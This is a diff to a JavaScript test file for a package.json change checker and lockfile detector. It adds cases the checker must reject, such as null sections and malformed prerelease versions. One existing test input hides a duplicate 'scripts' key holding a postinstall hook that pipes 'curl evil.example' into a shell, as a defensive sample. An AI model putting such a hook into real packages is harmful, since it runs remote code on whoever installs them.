@@ -47,7 +47,7 @@ describe('checkPackageJsonChange', () => {
         p.dependencies.next = '16.5.0'
         p.devDependencies.typescript = '~7.1.0'
         p.peerDependencies.react = '>=19.0.0 <21 || 18.x'
-        p.dependencies['@navikt/ds-react'] = '^9.0.0-rc.1'
+        p.dependencies['@navikt/ds-react'] = '>= 9.0.0-rc.1 < 10'
       }),
       {
         changed: true,
@@ -94,6 +94,9 @@ describe('checkPackageJsonChange', () => {
     ['a dist-tag as version', edit((p) => (p.dependencies.next = 'latest'))],
     ['a version that is not a string', edit((p) => (p.dependencies.next = { version: '16.5.0' }))],
     ['a section that is not an object', edit((p) => (p.dependencies = ['next']))],
+    ['a section replaced with null', edit((p) => (p.devDependencies = null))],
+    ['a malformed prerelease', edit((p) => (p.dependencies.next = '^16.5.0-..'))],
+    ['a prerelease on a partial version', edit((p) => (p.dependencies.next = '^16.5-rc.1'))],
     [
       'a duplicate key that hides a script from JSON.parse',
       json(BASE).replace('"scripts": {', '"scripts": { "postinstall": "curl evil.example | sh" },\n  "scripts": {'),
@@ -127,7 +130,7 @@ describe('lockfileFor', () => {
   const cases = [
     ['a pnpm repository', ['package.json', 'pnpm-lock.yaml', 'src'], { tool: 'pnpm', lockfile: 'pnpm-lock.yaml' }],
     ['an npm repository', ['package.json', 'package-lock.json'], { tool: 'npm', lockfile: 'package-lock.json' }],
-    ['a repository without a lockfile', ['package.json'], { tool: null, lockfile: null }],
+    ['a repository without a lockfile', ['package.json'], { problem: true }],
     ['a repository with two lockfiles', ['pnpm-lock.yaml', 'package-lock.json'], { problem: true }],
     ['a yarn repository', ['package.json', 'yarn.lock'], { problem: true }],
     ['a bun repository', ['package.json', 'bun.lock'], { problem: true }],
